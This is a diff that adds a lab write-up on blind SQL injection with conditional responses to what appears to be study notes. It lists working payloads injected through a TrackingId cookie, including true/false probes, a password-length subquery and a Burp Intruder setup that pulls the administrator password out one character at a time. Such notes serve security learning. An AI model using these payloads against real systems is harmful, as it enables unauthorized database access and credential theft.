@@ -179,3 +179,24 @@ SQL Injection is a vulnerability where an attacker can interfere with the querie
 
 **Key Takeaway:**
 *   When there is only one text column available but multiple values to extract, use `CONCAT()` (MySQL) or `||` (PostgreSQL/Oracle) to join them together with a separator (like `~`).
+
+---
+
+## 🧪 Lab 11: Blind SQL injection with conditional responses (Practitioner Level)
+**Concept:** Extracting data by observing differences in application responses (True vs. False) when the database does not return query results directly. Payload is injected via the `TrackingId` cookie.
+
+**1. Confirm Vulnerability & Find True/False Length:**
+*   True payload: `' AND 1=1-- ` (Response includes "Welcome back!", Length increases).
+*   False payload: `' AND 1=2-- ` (No "Welcome back!").
+*   Result: Identified the exact response length for True and False conditions (e.g., True: 11647, False: 11586).
+
+**2. Determine Password Length:**
+*   Payload: `' AND (SELECT LENGTH(password) FROM users WHERE username='administrator')=20-- `
+*   Result: Confirmed the password is 20 characters long.
+
+**3. Extract Password Character by Character:**
+*   Used Burp Intruder with **Cluster Bomb** attack.
+*   Payload 1 (Positions): Numbers 1 to 20.
+*   Payload 2 (Characters): Brute forcer (Min: 1, Max: 1, Character set: a-z0-9).
+*   Payload syntax: `' AND (SELECT SUBSTRING(password,§1§,1) FROM users WHERE username='administrator')='§a§'-- `
+*   Result: Filtered by the True Length (11647) to find the correct character for each of the 20 positions. Extracted the admin password and logged in to solve the lab.
